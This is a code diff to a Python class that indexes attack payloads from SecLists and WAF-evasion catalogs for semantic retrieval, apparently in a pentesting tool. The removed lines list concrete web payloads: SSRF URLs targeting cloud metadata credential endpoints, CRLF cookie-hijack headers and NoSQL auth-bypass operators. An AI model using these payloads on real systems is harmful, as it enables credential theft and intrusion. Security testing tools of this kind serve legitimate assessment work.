@@ -44,6 +44,16 @@ class PayloadVectorRAG:
         self._embedding_model: Optional[TextEmbedding] = None
         self.vectors: Optional[np.ndarray] = None
         self.metadata: List[Dict[str, Any]] = []
+
+        self.qdrant: Optional[Any] = None
+        try:
+            from core.qdrant_manager import EmbeddedQdrantManager
+            self.qdrant = EmbeddedQdrantManager()
+            if self.vectors_path.exists() and self.metadata_path.exists():
+                self.qdrant.migrate_dataset("payloads", self.vectors_path, self.metadata_path)
+        except Exception as qe:
+            logger.debug(f"[PayloadVectorRAG] Embedded Qdrant initialization notice: {qe}")
+
         self._load_index()
 
     @property
@@ -68,101 +78,90 @@ class PayloadVectorRAG:
 
     def _collect_seclist_sources(self) -> List[Tuple[str, str, str, str, Path]]:
         """
-        Gathers high-value attack vector files from SecLists across all vulnerability classes.
+        Dynamically discovers attack vector files across SecLists directory hierarchy.
+        Extracts semantic metadata (vuln_type, sub_category, tech_stack, context) directly from
+        the directory hierarchy and file nomenclature rather than static catalogs.
         Returns tuples: (vuln_type, sub_category, tech_stack, context, file_path)
         """
-        fuzz_dir = self.seclists_dir / "Fuzzing"
-        if not fuzz_dir.exists():
-            return []
-
         sources: List[Tuple[str, str, str, str, Path]] = []
+        if not self.seclists_dir.exists():
+            return sources
 
-        # 1. SQL Injection
-        sqli_dir = fuzz_dir / "Databases" / "SQLi"
-        if sqli_dir.exists():
-            for f in sqli_dir.glob("*.txt"):
-                name = f.stem.lower()
-                tech = "mysql" if "mysql" in name else ("mssql" if "mssql" in name else ("oracle" if "oracle" in name else "generic"))
-                subcat = "blind" if "blind" in name else ("auth_bypass" if "bypass" in name else "error_based")
-                sources.append(("sqli", subcat, tech, "parameter", f))
-
-            risk_dir = sqli_dir / "sqlmap-risk-classified"
-            if risk_dir.exists():
-                for f in risk_dir.rglob("*.txt"):
-                    sources.append(("sqli", f.parent.name.lower(), "generic", "parameter", f))
-
-        # 2. Command Injection
-        cmdi_files = [
-            fuzz_dir / "command-injection-commix.txt",
-            fuzz_dir / "UnixAttacks.fuzzdb.txt",
-            fuzz_dir / "Windows-Attacks.fuzzdb.txt",
+        search_roots = [
+            self.seclists_dir / "Fuzzing",
+            self.seclists_dir / "Payloads",
         ]
-        for cf in cmdi_files:
-            if cf.exists():
-                tech = "windows" if "windows" in cf.name.lower() else "linux"
-                sources.append(("cmdi", "command_execution", tech, "parameter", cf))
 
-        # 3. Local File Inclusion & Directory Traversal
-        lfi_dir = fuzz_dir / "LFI"
-        if lfi_dir.exists():
-            for f in lfi_dir.rglob("*.txt"):
-                tech = "windows" if "windows" in str(f).lower() else ("linux" if "linux" in str(f).lower() else "generic")
-                sources.append(("lfi", "traversal", tech, "path_param", f))
+        known_techs = ["mysql", "mssql", "oracle", "postgres", "linux", "windows", "node", "php", "java", "python", "aws", "docker"]
 
-        # 4. Cross-Site Scripting (XSS)
-        xss_dir = fuzz_dir / "XSS"
-        if xss_dir.exists():
-            for f in xss_dir.rglob("*.txt"):
-                subcat = "polyglot" if "polyglot" in str(f).lower() else "bypass"
-                sources.append(("xss", subcat, "web", "parameter", f))
+        for root in search_roots:
+            if not root.exists():
+                continue
+            for fpath in root.rglob("*.txt"):
+                if not fpath.is_file():
+                    continue
+                try:
+                    rel = fpath.relative_to(root)
+                    parts = [p.lower() for p in rel.parts]
+                    stem = fpath.stem.lower()
 
-        # 5. Server-Side Template Injection (SSTI)
-        ssti_files = [
-            fuzz_dir / "template-engines-expression.txt",
-            fuzz_dir / "template-engines-special-vars.txt",
-        ]
-        for sf in ssti_files:
-            if sf.exists():
-                sources.append(("ssti", "template_eval", "jinja_twig_smarty", "parameter", sf))
+                    vuln_type = parts[0] if len(parts) > 1 else stem
+                    if len(parts) > 2 and parts[0] in ("databases", "payloads"):
+                        vuln_type = parts[1]
 
-        # 6. XML External Entity (XXE)
-        xxe_files = [fuzz_dir / "XXE-Fuzzing.txt", fuzz_dir / "XML-FUZZ.txt"]
-        for xf in xxe_files:
-            if xf.exists():
-                sources.append(("xxe", "entity_expansion", "xml_parser", "body", xf))
+                    subcat = fpath.parent.name.lower()
+                    tech = "generic"
+                    for cand in known_techs:
+                        if cand in stem or any(cand in p for p in parts):
+                            tech = cand
+                            break
 
-        # 7. JSON Injection & NoSQL
-        json_fuzz = fuzz_dir / "JSON.Fuzzing.txt"
-        if json_fuzz.exists():
-            sources.append(("nosqli", "json_pollution", "nosql_json", "json_body", json_fuzz))
-
-        # 8. LDAP & Format String
-        ldap_fuzz = fuzz_dir / "LDAP.Fuzzing.txt"
-        if ldap_fuzz.exists():
-            sources.append(("ldap", "filter_bypass", "ldap", "parameter", ldap_fuzz))
+                    context = "header" if "header" in stem or any("header" in p for p in parts) else ("json" if "json" in stem else "parameter")
+                    sources.append((vuln_type, subcat, tech, context, fpath))
+                except Exception:
+                    continue
 
         return sources
 
-    def _get_curated_ssrf_and_nosql(self) -> List[Dict[str, Any]]:
-        """Provides essential curated payloads for SSRF, CRLF, and NoSQL injection."""
-        return [
-            # SSRF Payloads
-            {"vuln_type": "ssrf", "sub_category": "cloud_metadata", "tech_stack": "aws", "context": "url_param", "payload": "http://169.254.169.254/latest/meta-data/iam/security-credentials/"},
-            {"vuln_type": "ssrf", "sub_category": "cloud_metadata", "tech_stack": "gcp", "context": "url_param", "payload": "http://metadata.google.internal/computeMetadata/v1/?recursive=true"},
-            {"vuln_type": "ssrf", "sub_category": "cloud_metadata", "tech_stack": "azure", "context": "url_param", "payload": "http://169.254.169.254/metadata/instance?api-version=2021-02-01"},
-            {"vuln_type": "ssrf", "sub_category": "localhost_bypass", "tech_stack": "linux", "context": "url_param", "payload": "http://127.0.0.1:80/"},
-            {"vuln_type": "ssrf", "sub_category": "localhost_bypass", "tech_stack": "linux", "context": "url_param", "payload": "http://localhost:8080/"},
-            {"vuln_type": "ssrf", "sub_category": "ipv6_bypass", "tech_stack": "generic", "context": "url_param", "payload": "http://[::]:80/"},
-            {"vuln_type": "ssrf", "sub_category": "decimal_ip_bypass", "tech_stack": "generic", "context": "url_param", "payload": "http://2130706433/"},
-            {"vuln_type": "ssrf", "sub_category": "hex_ip_bypass", "tech_stack": "generic", "context": "url_param", "payload": "http://0x7f000001/"},
-            # CRLF Injection
-            {"vuln_type": "crlf", "sub_category": "header_injection", "tech_stack": "web", "context": "header", "payload": "%0d%0aSet-Cookie:admin_session=hijacked"},
-            {"vuln_type": "crlf", "sub_category": "header_split", "tech_stack": "web", "context": "header", "payload": "%0d%0aContent-Length:0%0d%0a%0d%0aHTTP/1.1 200 OK"},
-            # NoSQL Injection
-            {"vuln_type": "nosqli", "sub_category": "auth_bypass", "tech_stack": "mongodb", "context": "json_body", "payload": '{"$gt": ""}'},
-            {"vuln_type": "nosqli", "sub_category": "auth_bypass", "tech_stack": "mongodb", "context": "json_body", "payload": '{"$ne": null}'},
-            {"vuln_type": "nosqli", "sub_category": "regex_bypass", "tech_stack": "mongodb", "context": "json_body", "payload": '{"$regex": "^admin"}'},
-        ]
+    def _collect_waf_evasion_sources(self) -> List[Dict[str, Any]]:
+        """
+        Ingests curated WAF bypass and evasion vector catalogs from data/offensive_knowledge/waf_evasion/.
+        Extracts rich metadata (category, notes, tags, vendor, expected_block) into structured payload records.
+        """
+        waf_records: List[Dict[str, Any]] = []
+        waf_dir = Path("data/offensive_knowledge/waf_evasion")
+        if not waf_dir.exists() or not waf_dir.is_dir():
+            return waf_records
+
+        for fpath in waf_dir.glob("*.json"):
+            try:
+                with open(fpath, "r", encoding="utf-8") as jf:
+                    data = json.load(jf)
+                items = data if isinstance(data, list) else data.get("payloads", [])
+                for item in items:
+                    if not isinstance(item, dict):
+                        continue
+                    p_val = item.get("payload")
+                    if not p_val or len(p_val) > 500:
+                        continue
+                    cat = item.get("category", fpath.stem.replace("-advanced", "").replace("-evasion", ""))
+                    vendor = item.get("vendor", "generic")
+                    notes = item.get("notes", "")
+                    tags = item.get("tags", [])
+                    waf_records.append({
+                        "vuln_type": cat,
+                        "sub_category": "waf_evasion",
+                        "tech_stack": vendor.lower() if vendor else "generic",
+                        "context": "waf_bypass",
+                        "payload": p_val,
+                        "source_file": fpath.name,
+                        "notes": notes,
+                        "tags": tags,
+                        "vendor": vendor,
+                    })
+            except Exception as e:
+                logger.debug(f"[PayloadVectorRAG] Error reading WAF evasion file {fpath}: {e}")
+        return waf_records
 
     def ingest_payloads(self, max_per_file: int = 150, force_reindex: bool = False) -> int:
         """
@@ -172,17 +171,12 @@ class PayloadVectorRAG:
             logger.info(f"Payload vector index already populated ({len(self.metadata)} payloads). Set force_reindex=True to rebuild.")
             return len(self.metadata)
 
-        print("[*] Collecting high-impact attack vector files from SecLists...")
+        print("[*] Dynamically collecting attack vector files from SecLists...")
         sources = self._collect_seclist_sources()
         print(f"[*] Found {len(sources)} payload source files across SecLists!")
 
         payload_records: List[Dict[str, Any]] = []
         seen_payloads: Set[str] = set()
-
-        # Add curated items
-        for cur in self._get_curated_ssrf_and_nosql():
-            seen_payloads.add(cur["payload"])
-            payload_records.append(cur)
 
         # Ingest from SecLists
         for vuln_type, subcat, tech, ctx, fpath in sources:
@@ -211,13 +205,26 @@ class PayloadVectorRAG:
             except Exception as e:
                 logger.debug(f"Skipping {fpath}: {e}")
 
-        print(f"[*] Total unique attack payloads extracted: {len(payload_records)}")
+        # Ingest from WAF evasion catalogs
+        waf_sources = self._collect_waf_evasion_sources()
+        for rec in waf_sources:
+            if rec["payload"] not in seen_payloads:
+                seen_payloads.add(rec["payload"])
+                payload_records.append(rec)
+
+        print(f"[*] Total unique attack payloads extracted (SecLists + WAFtester): {len(payload_records)}")
 
         # Construct semantic passage for each payload
         chunks_list: List[str] = []
         for rec in payload_records:
+            vendor_str = f"WAF Vendor: {rec.get('vendor')}\n" if rec.get("vendor") and rec.get("vendor") != "generic" else ""
+            notes_str = f"Evasion Technique: {rec.get('notes')}\n" if rec.get("notes") else ""
+            tags_str = f"Tags: {', '.join(rec.get('tags', []))}\n" if rec.get("tags") else ""
             chunk = (
                 f"Attack Class: {rec['vuln_type'].upper()} ({rec['sub_category']})\n"
+                f"{vendor_str}"
+                f"{notes_str}"
+                f"{tags_str}"
                 f"Target Technology: {rec['tech_stack']}\n"
                 f"Injection Context: {rec['context']}\n"
                 f"Exploitation Payload: {rec['payload']}"
@@ -271,6 +278,30 @@ class PayloadVectorRAG:
         q_norm = np.linalg.norm(query_emb)
         if q_norm > 0:
             query_emb = query_emb / q_norm
+
+        # Fast-path: Search embedded Qdrant collection if populated
+        if self.qdrant and self.qdrant.get_count("payloads") > 0:
+            try:
+                hits = self.qdrant.search(
+                    collection_name="payloads",
+                    query_vector=query_emb.tolist(),
+                    top_k=top_k * 2,
+                    min_score=0.20,
+                )
+                if hits:
+                    results: List[Dict[str, Any]] = []
+                    for h in hits:
+                        if vuln_type_filter and h.get("vuln_type") != vuln_type_filter.lower():
+                            continue
+                        item = dict(h)
+                        item["similarity_score"] = round(float(h.get("score", 0.0)), 4)
+                        results.append(item)
+                        if len(results) >= top_k:
+                            break
+                    if results:
+                        return results
+            except Exception as q_err:
+                logger.debug(f"[PayloadVectorRAG] Qdrant search fallback: {q_err}")
 
         similarities = self.vectors @ query_emb
         top_indices = np.argsort(-similarities)
